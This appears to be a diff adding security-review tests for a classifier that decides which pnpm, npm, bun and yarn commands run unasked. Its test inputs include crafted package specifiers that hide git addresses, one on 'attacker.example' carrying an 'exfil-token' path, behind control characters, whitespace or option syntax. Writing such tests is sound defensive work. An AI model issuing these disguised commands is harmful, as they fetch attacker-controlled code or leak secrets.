@@ -1459,3 +1459,65 @@ describe("the fifth security review of #1221 (item 287b)", () => {
     expect(misread([["pnpm view react", "read"], ["pnpm info --json react", "read"], ["npm --silent view react", "read"], ["npm explain react", "read"]])).toEqual([]);
   });
 });
+
+describe("the sixth security review of #1221 (item 287b)", () => {
+  const LEVELS: KitLevel[] = ["asks_every_time", "edits_alone", "edits_and_safe_commands", "everything_in_project"];
+  const aloneAt = (line: string) => LEVELS.filter((level) => answer(line, level) === "alone");
+  const asks = (lines: string[]) => {
+    for (const line of lines) {
+      expect([line, aloneAt(line)]).toEqual([line, []]);
+      expect([line, readCommand(line, at).action]).toEqual([line, "unknown"]);
+    }
+  };
+
+  it("reads an option joined to its value by the value alone", () => {
+    // read whole, `--filter=@manut/desktop` looked like the name `--filter=` followed by the address `manut/desktop`
+    const named: Step[] = [
+      ["pnpm ls --filter=@manut/desktop", "read"],
+      ["pnpm why react --filter=@manut/desktop", "read"],
+      ["pnpm outdated --filter=@manut/desktop", "read"],
+      ["npm ls --workspace=@manut/desktop", "read"],
+    ];
+    expect(misread(named)).toEqual([]);
+    asks(["pnpm ls --filter=git@attacker.example:exfil-token/y.git", "pnpm ls --filter=./apps/web"]);
+  });
+
+  it("finds each address npm-package-arg reads past the fifth review's checks", () => {
+    // npm's own npm-package-arg 13.0.2 and hosted-git-info 9.0.3 read each, offline on this Mac, as a git address or a
+    // folder: a URL parser drops tabs and newlines and trims spaces and control characters, and a leading `.` is a folder
+    asks([
+      "pnpm view @s/x@git@gist.github.com:abc123",
+      "pnpm view x@1:p@gist.github.com:abc123",
+      "pnpm view @s/x@a.b@gist.github.com:abc123",
+      "pnpm view x@:p@gist.github.com:abc123",
+      "pnpm view ' gist:abc'",
+      "pnpm view 'x@ gist:abc'",
+      "pnpm view '\tgist:abc'",
+      "pnpm view ' github:a'",
+      "pnpm view '\u0001gist:abc'",
+      "pnpm view 'gi\tst:abc'",
+      "pnpm view 'gi\nst:abc'",
+      "pnpm view ' @attacker.example:x'",
+      "pnpm view ..",
+      "pnpm view x@..",
+      "pnpm view @scope/pkg@..",
+      "pnpm view x@.foo",
+      "pnpm view .",
+    ]);
+    const names: Step[] = [
+      ["pnpm view @manut/desktop", "read"],
+      ["pnpm view @manut/desktop@1.0.0", "read"],
+      ["pnpm view react", "read"],
+      ["pnpm view react@19", "read"],
+      ["pnpm view react@~1.2.3", "read"],
+      ["pnpm view react@^19.0.0", "read"],
+    ];
+    expect(misread(names)).toEqual([]);
+  });
+
+  it("reads explain as npm's alone", () => {
+    // bun 1.4.5 and yarn 1 have no explain, and run a script or a program of that name
+    asks(["bun explain react", "yarn explain react"]);
+    expect(misread([["npm explain react", "read"]])).toEqual([]);
+  });
+});
